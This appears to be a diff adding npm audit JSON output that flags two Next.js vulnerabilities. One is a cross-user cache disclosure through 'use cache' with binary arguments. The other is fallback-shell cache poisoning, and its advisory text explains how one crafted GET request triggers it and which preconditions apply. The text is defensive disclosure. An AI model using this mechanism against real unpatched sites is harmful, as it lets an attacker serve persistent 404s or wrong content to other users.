+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/vercel/next.js/security/advisories/GHSA-rhh4-g77r-r9qj\n- https://nvd.nist.gov/vuln/detail/CVE-2026-119349\n- https://github.com/vercel/next.js/commit/6596840a0fa3c2633735b05e41ca3d9ab01ece41\n- https://github.com/vercel/next.js/releases/tag/v16.4.5\n- https://nextjs.org/blog/november-2026-security-release\n- https://github.com/advisories/GHSA-rhh4-g77r-r9qj",
+      "created": "2026-11-19T22:20:11.000Z",
+      "id": 1248084,
+      "npm_advisory_id": null,
+      "overview": "Next.js App Router applications that pass binary arguments (such as Uint8Array or Blob values) to functions using the `use cache` directive can produce identical cache keys for distinct arguments, allowing cached results to be shared across users — cross-user disclosure of cached data or cache poisoning. This affects applications using `use cache` with binary arguments.",
+      "reported_by": null,
+      "title": "Next.js: Cross-user cache disclosure and poisoning in Next.js use cache with binary arguments",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-119349"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "next",
+      "vulnerable_versions": ">=16.0.0 <=16.4.4",
+      "github_advisory_id": "GHSA-rhh4-g77r-r9qj",
+      "recommendation": "Upgrade to version 16.4.5 or later",
+      "patched_versions": ">=16.4.5",
+      "updated": "2026-11-19T22:20:14.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-694"
+      ],
+      "url": "https://github.com/advisories/GHSA-rhh4-g77r-r9qj"
+    },
+    "1248085": {
+      "findings": [
+        {
+          "version": "16.4.3",
+          "paths": [
+            "web>next"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/vercel/next.js/security/advisories/GHSA-vvgp-ww4w-46vf\n- https://nvd.nist.gov/vuln/detail/CVE-2026-119350\n- https://github.com/vercel/next.js/commit/18eeffb5fabd91911852d44cf56948b3f2cbee04\n- https://github.com/vercel/next.js/releases/tag/v16.4.5\n- https://nextjs.org/blog/november-2026-security-release\n- https://github.com/advisories/GHSA-vvgp-ww4w-46vf",
+      "created": "2026-11-19T22:18:08.000Z",
+      "id": 1248085,
+      "npm_advisory_id": null,
+      "overview": "Self-hosted Next.js applications served with `next start` and built with `cacheComponents: true` but without Partial Prefetching accept a request-supplied route param value as a prerender placeholder. One unauthenticated GET request can poison the fallback shell cache entry that a family of routes shares.\n\nSuch a route is served from a shell that keeps its never-prerenderable params as placeholders, so every value of those params shares one cache entry. A path segment equal to the percent-encoded, bracketed name of its own route param is treated as an unresolved placeholder, and only that param is deferred. A layout above it then renders its concrete value into the shell during the blocking render, and the result, including its HTTP status, is stored under the shared key.\n\nDepending on the application, the stored entry is one of the following:\n\n- A persistent 404, when the layout rejects the value with `notFound()`: served to every URL under the shell key with `\"revalidate\": false`, across server restarts, with no error logged.\n- A substituted param value, when the layout renders the value: the server-rendered HTML renders the attacker's value for that param in place of the visitor's own. A JavaScript client corrects it on hydration. No markup or script injection is possible, and no data is disclosed.\n\n### Preconditions\n\n1. `cacheComponents: true` with `partialPrefetching` unset or `false`.\n2. Self-hosted serving with `next start`.\n3. A dynamic route with a prerenderable param (`generateStaticParams`) whose requested value was not generated at build time.\n4. At least two never-prerenderable params below it: a layout reading the shallower one inside a Suspense boundary, and a deeper one the request supplies as the placeholder.\n5. A blocking fallback shell.\n\n### Workarounds\n\nSet `partialPrefetching: true` in `next.config`. Otherwise, apps should upgrade to the patched version as soon as possible.",
+      "reported_by": null,
+      "title": "Next.js: Cache poisoning of shared fallback shells in Cache Components via request-supplied placeholder route params",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-119350"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "next",
+      "vulnerable_versions": ">=16.4.0 <=16.4.4",
+      "github_advisory_id": "GHSA-vvgp-ww4w-46vf",
+      "recommendation": "Upgrade to version 16.4.5 or later",
+      "patched_versions": ">=16.4.5",
+      "updated": "2026-11-19T22:18:08.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-349"
+      ],
+      "url": "https://github.com/advisories/GHSA-vvgp-ww4w-46vf"
+    }
+  },
+  "muted": [],
+  "metadata": {
+    "vulnerabilities": {
+      "info": 0,
+      "low": 0,
+      "moderate": 10,
+      "high": 1,
+      "critical": 0
+    },
+    "dependencies": 1892,
+    "devDependencies": 0,
+    "optionalDependencies": 0,
+    "totalDependencies": 1892
+  }
+}
